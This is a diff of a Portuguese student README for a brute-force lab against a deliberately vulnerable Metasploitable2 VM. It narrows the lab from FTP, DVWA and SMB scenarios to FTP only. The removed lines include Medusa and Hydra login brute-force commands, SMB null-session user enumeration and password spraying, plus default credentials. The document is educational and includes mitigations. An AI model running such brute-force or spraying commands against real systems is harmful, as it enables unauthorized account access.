@@ -1,19 +1,10 @@
-# Brute Force com Medusa em Ambiente Controlado (Kali Linux + Metasploitable2 + DVWA)
+# Simulação de Ataque de Força Bruta em FTP com Kali Linux e Medusa
 
 > Projeto prático do desafio **"Ataques de Força Bruta com Kali Linux e Medusa"** (Digital Innovation One), feito por **André Felipe Pereira Barbosa**, estudante de Sistemas de Informação na UNIMONTES.
 
-Este repositório documenta a configuração de um laboratório isolado para simular e estudar ataques de **força bruta** contra três serviços diferentes — FTP, um formulário de login web (DVWA) e SMB — usando o **Medusa** no **Kali Linux**, com alvo o **Metasploitable 2**. O objetivo é didático: entender como o ataque funciona, como detectá-lo e, principalmente, como **mitigá-lo**.
+Este repositório documenta a configuração de um laboratório isolado para simular e estudar um ataque de **força bruta** contra um serviço **FTP**, usando o **Medusa** no **Kali Linux**, com alvo o **Metasploitable 2**. O objetivo é didático: entender como o ataque funciona, como detectá-lo e, principalmente, como **mitigá-lo**.
 
-> ⚠️ **Uso ético**: todos os testes aqui foram feitos em máquinas virtuais isoladas, criadas propositalmente vulneráveis para fins de estudo (Metasploitable2, DVWA). Nunca utilize essas técnicas contra sistemas que não sejam seus ou para os quais você não tenha autorização explícita por escrito. Força bruta não autorizada contra sistemas de terceiros é crime.
-
-**Status do laboratório:**
-
-| Cenário | Status |
-|---|---|
-| Reconhecimento (ping + Nmap) | ✅ Executado, com evidências |
-| Força bruta em FTP | ✅ Executado, credencial encontrada (`msfadmin`/`msfadmin`) |
-| Automação de login no DVWA | 🔜 Metodologia documentada, execução em andamento |
-| Enumeração + Password Spraying em SMB | 🔜 Metodologia documentada, execução em andamento |
+> ⚠️ **Uso ético**: todos os testes aqui foram feitos em uma máquina virtual isolada, criada propositalmente vulnerável para fins de estudo (Metasploitable2). Nunca utilize essas técnicas contra sistemas que não sejam seus ou para os quais você não tenha autorização explícita por escrito. Força bruta não autorizada contra sistemas de terceiros é crime.
 
 ---
 
@@ -22,14 +13,12 @@ Este repositório documenta a configuração de um laboratório isolado para sim
 - [1. Visão geral do ambiente](#1-visão-geral-do-ambiente)
 - [2. Configuração da rede (VirtualBox)](#2-configuração-da-rede-virtualbox)
 - [3. Solução de problemas comuns do Metasploitable2](#3-solução-de-problemas-comuns-do-metasploitable2)
-- [4. Reconhecimento (Nmap)](#4-reconhecimento-nmap)
-- [5. Cenário 1 — Força bruta em FTP](#5-cenário-1--força-bruta-em-ftp)
-- [6. Cenário 2 — Automação de login no DVWA](#6-cenário-2--automação-de-login-no-dvwa)
-- [7. Cenário 3 — Enumeração e Password Spraying em SMB](#7-cenário-3--enumeração-e-password-spraying-em-smb)
-- [8. Recomendações de mitigação](#8-recomendações-de-mitigação)
-- [9. Estrutura do repositório](#9-estrutura-do-repositório)
-- [10. Conclusões e aprendizados](#10-conclusões-e-aprendizados)
-- [11. Referências](#11-referências)
+- [4. Reconhecimento (ping + Nmap)](#4-reconhecimento-ping--nmap)
+- [5. Força bruta em FTP com Medusa](#5-força-bruta-em-ftp-com-medusa)
+- [6. Recomendações de mitigação](#6-recomendações-de-mitigação)
+- [7. Estrutura do repositório](#7-estrutura-do-repositório)
+- [8. Conclusões e reflexões sobre o processo](#8-conclusões-e-reflexões-sobre-o-processo)
+- [9. Referências](#9-referências)
 
 ---
 
@@ -37,9 +26,8 @@ Este repositório documenta a configuração de um laboratório isolado para sim
 
 | Componente | Função | IP (rede host-only) |
 |---|---|---|
-| Kali Linux | Máquina atacante — Nmap, Medusa, enum4linux, rpcclient | `192.168.56.10x` |
-| Metasploitable 2 | Alvo vulnerável — FTP (vsftpd), SMB (Samba), MySQL, etc. | `192.168.56.10x` |
-| DVWA | Aplicação web vulnerável (pode rodar dentro do próprio Metasploitable2 ou em VM/contêiner à parte) | mesmo IP do serviço web alvo |
+| Kali Linux | Máquina atacante — Nmap, Medusa | `192.168.56.10x` |
+| Metasploitable 2 | Alvo vulnerável — FTP (vsftpd) | `192.168.56.101` |
 
 **Ferramentas usadas:**
 
@@ -47,8 +35,6 @@ Este repositório documenta a configuração de um laboratório isolado para sim
 - `Kali Linux` — distribuição de pentest
 - `Medusa` — ferramenta de força bruta multi-protocolo
 - `Nmap` — reconhecimento e mapeamento de portas/serviços
-- `enum4linux` / `rpcclient` — enumeração de usuários via SMB
-- `DVWA` (Damn Vulnerable Web Application) — alvo do cenário web
 
 ---
 
@@ -60,31 +46,25 @@ Para o laboratório funcionar com segurança (sem expor o tráfego de ataque par
 2. Em **cada VM** (Kali e Metasploitable2): `Configurações > Rede > Adaptador 1` → **Habilitado**, conectado a **"Rede Exclusiva do Hospedeiro (Host-Only)"**, selecionando a rede criada no passo 1.
 3. Ligue as duas VMs e confirme o IP de cada uma:
    - No Kali: `ip a` (interface `eth0`/`enp0s3`)
-   - No Metasploitable2: login `msfadmin` / senha `msfadmin` (credencial padrão, documentada oficialmente) → `ifconfig`
-
-> Dica: se preferir, pode usar **Rede Interna** (Internal Network) em vez de Host-Only — a diferença é que Host-Only também permite acesso da sua máquina física à VM (útil para abrir o DVWA no navegador do Kali).
+   - No Metasploitable2: login `msfadmin` / senha `msfadmin` (credencial padrão, documentada oficialmente) → `ifconfig` (**não** `ipconfig` — esse é comando do Windows)
 
 ---
 
 ## 3. Solução de problemas comuns do Metasploitable2
 
-Se a VM do Metasploitable2 está dando erro, os problemas mais comuns (em ordem de frequência) são:
+A VM do Metasploitable2 é uma imagem antiga (Ubuntu 8.04, kernel 2.6.24) e costuma travar o boot em configurações padrão de VirtualBox modernas. Problemas enfrentados e soluções que funcionaram:
 
-| Sintoma | Causa provável | Solução |
+| Sintoma | Causa | Solução |
 |---|---|---|
-| VM não liga / tela preta travada no boot | Tipo de virtualização errado | Em `Configurações > Sistema > Aceleração`, teste alternar **VT-x/AMD-V habilitado/desabilitado**; confirme virtualização habilitada na BIOS/UEFI do host |
-| "FATAL: No bootable medium found" | Disco `.vmdk` não anexado corretamente | Em `Configurações > Armazenamento`, confirme que o `Metasploitable.vmdk` está anexado ao controlador SATA/IDE |
-| VM liga mas fica travada em "Checking battery state" | Normal em alguns builds antigos | Aguarde ~1–2 min; se não passar, pressione Enter no console |
-| Login trava / console não aceita digitação | Integração de mouse/teclado | Clique dentro da janela do console antes de digitar; `msfadmin`/`msfadmin` |
-| Sem rede / `ifconfig` não mostra IP | Adaptador não está em Host-Only, ou interface down | `sudo dhclient eth0` dentro da VM; confirme o adaptador no VirtualBox |
-| Erro "VT-x is not available" | Virtualização aninhada não habilitada (se o host já é uma VM) ou outra ferramenta (Hyper-V/WSL2) usando o hypervisor | No Windows, desative Hyper-V/Memória Integrada se não for usar; no Kali como host, confirme `egrep -c '(vmx|svm)' /proc/cpuinfo` > 0 |
-| Erro genérico "Kernel panic" | VM corrompida no download/extração | Baixe novamente o `.zip` oficial do Metasploitable2 e verifique o hash/checksum antes de extrair |
+| Boot trava indefinidamente em "Starting up..." no console | **2 ou mais CPUs atribuídas à VM** — esse kernel antigo não lida bem com múltiplos núcleos | Em `Configurações > Sistema > Processador`, deixar **1 CPU** |
+| "FATAL: No bootable medium found" | Disco `.vmdk` não anexado corretamente | Em `Configurações > Armazenamento`, confirmar que o `Metasploitable.vmdk` está anexado ao controlador SATA/IDE |
+| Sem rede / `ifconfig` não mostra IP | Adaptador não está em Host-Only, ou interface down | `sudo dhclient eth0` dentro da VM; confirmar o adaptador no VirtualBox |
 
-> Se o erro específico tiver uma mensagem de texto, vale colar a mensagem exata — ela encurta bastante o diagnóstico.
+Outros ajustes que também ajudam nesse tipo de imagem antiga, caso o problema persista mesmo com 1 CPU: desabilitar **I/O APIC** (`Sistema > Placa-mãe`) e trocar a **Interface de Paravirtualização** para "Legada" (`Sistema > Aceleração`).
 
 ---
 
-## 4. Reconhecimento (Nmap)
+## 4. Reconhecimento (ping + Nmap)
 
 Script: [`scripts/01_descobrir_host.sh`](scripts/01_descobrir_host.sh)
 
@@ -119,11 +99,11 @@ PORT    STATE SERVICE
 445/tcp open  microsoft-ds
 ```
 
-Confirmado: FTP (21), HTTP (80) e SMB (139/445) estão abertos — os três alvos do desafio.
+Confirmado: a porta FTP (21) está aberta — alvo do ataque a seguir.
 
 ---
 
-## 5. Cenário 1 — Força bruta em FTP
+## 5. Força bruta em FTP com Medusa
 
 Script de referência: [`scripts/02_ftp_bruteforce.sh`](scripts/02_ftp_bruteforce.sh)
 
@@ -192,113 +172,23 @@ Remote system type is UNIX.
 
 ![Login FTP bem-sucedido com a credencial encontrada](images/07-ftp-login-sucesso.png)
 
-Acesso confirmado — a conta `msfadmin` do Metasploitable2 estava protegida apenas por uma senha fraca e previsível, exatamente o tipo de falha que uma política de senha forte + bloqueio por tentativas (ver [mitigações](#8-recomendações-de-mitigação)) teria impedido.
+Acesso confirmado — a conta `msfadmin` do Metasploitable2 estava protegida apenas por uma senha fraca e previsível, exatamente o tipo de falha que uma política de senha forte + bloqueio por tentativas (ver [mitigações](#6-recomendações-de-mitigação)) teria impedido.
 
 ---
 
-## 6. Cenário 2 — Automação de login no DVWA
-
-Script: [`scripts/03_dvwa_bruteforce.sh`](scripts/03_dvwa_bruteforce.sh)
-
-1. Acesse `http://192.168.56.101/dvwa/` no navegador do Kali e, após login inicial (`admin`/`password`, credencial padrão do DVWA), vá em **DVWA Security** e defina o nível como **Low** (necessário para o form não ter proteções extras, propositalmente, para fins didáticos).
-2. Capture um `PHPSESSID` e o `user_token` (token CSRF) válidos da página de login:
-
-```bash
-curl -s -c cookies.txt http://192.168.56.101/dvwa/login.php | grep user_token
-```
-
-3. Rode o Medusa com o módulo `web-form`:
-
-```bash
-medusa -h 192.168.56.101 \
-       -U wordlists/usuarios.txt \
-       -P wordlists/senhas.txt \
-       -M web-form \
-       -m FORM:"/dvwa/login.php" \
-       -m DENY-SIGNAL:"login.php" \
-       -m FORM-DATA:"username=^USER^&password=^PASS^&user_token=<TOKEN>&Login=Login" \
-       -m COOKIE:"PHPSESSID=<SESSID>;security=low" \
-       -t 4 -f -v 6
-```
-
-> O `user_token` do DVWA muda a cada requisição de página — por isso o script precisa capturar um token novo antes de cada execução (ou automatizar a extração com `curl`/`grep` antes de chamar o Medusa, como feito no script).
-
-**Alternativa equivalente (Hydra, mais usada neste tipo de form):**
-
-```bash
-hydra -L wordlists/usuarios.txt -P wordlists/senhas.txt \
-  192.168.56.101 http-post-form \
-  "/dvwa/login.php:username=^USER^&password=^PASS^&user_token=<TOKEN>&Login=Login:F=Login failed:H=Cookie: PHPSESSID=<SESSID>; security=low"
-```
-
-**Resultado esperado:**
-
-```
-ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: password [SUCCESS]
-```
-
-📷 *`images/03-dvwa-security-low.png` / `images/03-dvwa-medusa.png`*
-
----
-
-## 7. Cenário 3 — Enumeração e Password Spraying em SMB
-
-Script: [`scripts/04_smb_spray.sh`](scripts/04_smb_spray.sh)
-
-### 7.1 Enumeração de usuários (sessão nula)
-
-```bash
-enum4linux -U 192.168.56.101
-
-# ou, diretamente:
-rpcclient -U "" -N 192.168.56.101 -c "enumdomusers"
-```
-
-O Metasploitable2/Samba antigo permite **sessões nulas** (autenticação vazia), o que expõe a lista de usuários do sistema sem precisar de credenciais — essa é, em si, uma vulnerabilidade a ser corrigida (ver seção de mitigação).
-
-**Saída esperada:**
-
-```
-user:[msfadmin] rid:[0x3e8]
-user:[user] rid:[0x3eb]
-user:[service] rid:[0x3ec]
-user:[postgres] rid:[0x3ee]
-```
-
-### 7.2 Password Spraying
-
-Diferente do brute force clássico (muitas senhas em um usuário), o **password spray** testa **poucas senhas comuns em muitos usuários**, o que reduz o risco de bloqueio de conta por tentativas excessivas:
-
-```bash
-medusa -h 192.168.56.101 \
-       -U usuarios_smb_enumerados.txt \
-       -P wordlists/senhas.txt \
-       -M smbnt \
-       -t 2 -f -v 6
-```
-
-**Resultado esperado:**
-
-```
-ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
-```
-
-📷 *`images/04-enum4linux.png` / `images/04-smb-medusa.png`*
-
----
-
-## 8. Recomendações de mitigação
+## 6. Recomendações de mitigação
 
 Resumo completo em [`docs/mitigacoes.md`](docs/mitigacoes.md). Destaques:
 
-- **FTP**: desabilitar login anônimo, usar FTPS/SFTP, rate limiting (fail2ban), senhas fortes.
-- **Web (DVWA/geral)**: CAPTCHA após N tentativas, rate limiting por IP/conta, lockout progressivo, mensagens de erro genéricas, MFA, validação correta de CSRF.
-- **SMB**: desabilitar sessões nulas (`map to guest = never`), política de lockout de conta, segmentação de rede, desabilitar SMBv1.
-- **Geral**: nunca usar credenciais padrão, monitoramento centralizado (SIEM), alertas de reconhecimento, testes de segurança recorrentes.
+- Desabilitar login anônimo e usar FTPS/SFTP (tráfego cifrado) em vez de FTP puro.
+- Rate limiting / `fail2ban` para bloquear IP após N tentativas falhas.
+- Política de senha forte — a credencial encontrada aqui (`msfadmin`) é exatamente o tipo de senha fraca e previsível que deveria ser banida por política.
+- Monitoramento dos logs de autenticação para detectar picos de tentativas.
+- Nunca usar credenciais padrão em ambientes reais.
 
 ---
 
-## 9. Estrutura do repositório
+## 7. Estrutura do repositório
 
 ```
 brute-force-medusa/
@@ -308,34 +198,27 @@ brute-force-medusa/
 │   ├── senhas.txt
 │   └── README.md
 ├── scripts/
-│   ├── 01_descobrir_host.sh
-│   ├── 02_ftp_bruteforce.sh
-│   ├── 03_dvwa_bruteforce.sh
-│   └── 04_smb_spray.sh
+│   ├── 01_descobrir_host.sh       # ping + nmap
+│   └── 02_ftp_bruteforce.sh       # ataque de força bruta em FTP
 ├── docs/
 │   └── mitigacoes.md
-└── images/                        # capturas de tela do laboratório
+└── images/                        # capturas de tela reais do laboratório
 ```
 
 ---
 
-## 10. Conclusões e aprendizados
+## 8. Conclusões e reflexões sobre o processo
 
-Este laboratório demonstrou, na prática, como ataques de força bruta variam conforme o protocolo-alvo:
+O laboratório confirmou, na prática, como um serviço protegido só por uma senha fraca cai em segundos a um ataque de dicionário simples: com 4 usuários e 4 senhas (16 combinações), o Medusa encontrou a credencial válida quase imediatamente. A defesa mais eficaz não é um único controle, mas a combinação de senha forte, limitação de tentativas e monitoramento ativo dos logs.
 
-- **FTP** é o caso mais simples de automatizar (texto puro, resposta binária sucesso/falha).
-- **Formulários web** exigem lidar com estado de sessão (cookies) e tokens CSRF, o que torna a automação mais sensível a configuração correta.
-- **SMB** mostrou como **reconhecimento (enumeração de usuários)** pode anteceder o ataque propriamente dito, e como **password spraying** é uma técnica de evasão de lockout.
-
-Em todos os casos, a defesa mais eficaz não é um único controle, mas a combinação de: senhas fortes, limitação de tentativas, MFA e monitoramento ativo dos logs de autenticação.
+Vale registrar também uma reflexão sobre o próprio processo de aprendizagem: nas aulas deste tópico específico, senti que a professora parecia apenas seguir um roteiro pronto, sem domínio real das ferramentas usadas nem explicar de fato como tudo funciona por trás — diferente de professores anteriores da trilha, que demonstravam dominar as ferramentas, explicar o raciocínio por trás de cada comando e documentar bem o que estavam ensinando. Isso tornou essa etapa mais difícil de acompanhar e exigiu bem mais pesquisa e tentativa-e-erro por conta própria para entender os detalhes (como a diferença entre `ifconfig` e `ipconfig`, ou a causa de um boot travado por configuração de CPU da VM) do que nos módulos anteriores.
 
 ---
 
-## 11. Referências
+## 9. Referências
 
 - [Medusa – Documentação oficial](http://www.foofus.net/jmk/medusa/medusa.html)
 - [Kali Linux – Site oficial](https://www.kali.org/)
-- [DVWA – Damn Vulnerable Web Application](http://www.dvwa.co.uk/)
 - [Nmap – Manual oficial](https://nmap.org/book/)
 - [Metasploitable2 – Rapid7 Docs](https://docs.rapid7.com/metasploit/metasploitable-2/)
 - Desafio original: Digital Innovation One (DIO) — trilha de Segurança da Informação
